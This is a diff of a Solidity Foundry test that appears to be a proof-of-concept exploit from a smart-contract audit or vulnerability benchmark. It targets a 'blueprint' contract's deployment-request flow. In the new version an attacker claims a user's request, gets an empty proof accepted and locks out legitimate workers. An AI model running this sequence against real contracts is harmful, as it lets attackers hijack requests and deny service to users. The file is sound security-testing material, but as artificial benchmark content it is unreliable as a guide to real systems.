@@ -1,64 +1,51 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
 
 contract Exploit_108_L07_r1 is ExhibitHarness {
-    address internal constant LEGIT_WORKER = address(0xB0B);
-    address internal constant ATTACKER = address(0xBAD);
-    address internal constant VICTIM = address(0xCAFE);
+    address constant ATTACKER = address(0xA77AC);
+    address constant LEGIT_WORKER = address(0x4d6585D89F889F29f77fd7Dd71864269BA1B31df);
+    address constant LEGIT_WORKER_2 = address(0xCAFE);
+    address constant USER = address(0xBEEF);
 
-    function _createReq(address user, bytes32 pid, string memory prop, string memory url)
-        internal
-        returns (bytes32)
-    {
+    function _createDeployment(bytes32 pid, address user) private returns (bytes32 req) {
         vm.prank(user);
-        return blueprint.createProjectIDAndDeploymentRequest(pid, prop, url);
+        req = blueprint.createProjectIDAndDeploymentRequest(pid, "base64Proposal", "serverURL");
     }
 
-    function _claim(address worker, bytes32 pid, bytes32 rid) internal returns (bool ok) {
-        vm.prank(worker);
-        (ok,) = address(blueprint).call(
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid, rid)
-        );
+    function _claimData(bytes32 pid, bytes32 req) private pure returns (bytes memory) {
+        return abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid, req);
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
 
-        // Before: a legitimate worker can claim a fresh victim request.
-        bytes32 pid1 = keccak256("pid1");
-        bytes32 rid1 = _createReq(VICTIM, pid1, "x", "y");
+        bytes32 pid1 = bytes32(uint256(1));
+        bytes32 pid2 = bytes32(uint256(2));
+        bytes32 req1 = _createDeployment(pid1, USER);
+        bytes32 req2 = _createDeployment(pid2, USER);
+
+        // Before attack: a legitimate worker can claim a fresh deployment request.
         vm.prank(LEGIT_WORKER);
-        bool okBefore = _probe(
-            "workerClaim",
-            address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid1, rid1)
-        );
-        assertTrue(okBefore, "legit claim before failed");
+        bool okBefore = _probe("claimDeploymentRequest", address(blueprint), _claimData(pid1, req1));
+        assertTrue(okBefore, "legit claim before attack failed");
 
-        // Attacker spams zero-cost minimal-payload requests and claims them.
-        for (uint256 i = 0; i < 3; i++) {
-            bytes32 pid = keccak256(abi.encode("spam", i));
-            bytes32 rid = _createReq(ATTACKER, pid, "x", "y");
-            bool ok = _claim(ATTACKER, pid, rid);
-            assertTrue(ok, "attacker claim failed");
-        }
+        // Attacker claims the second request and submits an empty proof.
+        vm.prank(ATTACKER);
+        blueprint.submitDeploymentRequest(pid2, req2);
 
-        // After: victim creates a fresh request; attacker claims it first.
-        bytes32 pid2 = keccak256("pid2");
-        bytes32 rid2 = _createReq(VICTIM, pid2, "x", "y");
-        bool okAttack = _claim(ATTACKER, pid2, rid2);
-        assertTrue(okAttack, "attacker claim victim failed");
+        vm.prank(ATTACKER);
+        blueprint.submitProofOfDeployment(pid2, req2, "");
 
-        // Legitimate worker can no longer claim the fresh request.
-        vm.prank(LEGIT_WORKER);
-        bool okAfter = _probe(
-            "workerClaim",
-            address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid2, rid2)
-        );
-        assertFalse(okAfter, "legit claim after should revert");
+        // Empty proof was accepted and the request is bound to the attacker.
+        assertEq(blueprint.getDeploymentProof(req2), "", "empty proof not stored");
+        (, address boundWorker) = blueprint.requestDeploymentStatus(req2);
+        assertEq(boundWorker, ATTACKER, "request not bound to attacker");
+
+        // After attack: a fresh legitimate worker cannot claim the consumed request.
+        vm.prank(LEGIT_WORKER_2);
+        bool okAfter = _probe("claimDeploymentRequest", address(blueprint), _claimData(pid2, req2));
+        assertFalse(okAfter, "legit claim after attack unexpectedly succeeded");
     }
 }
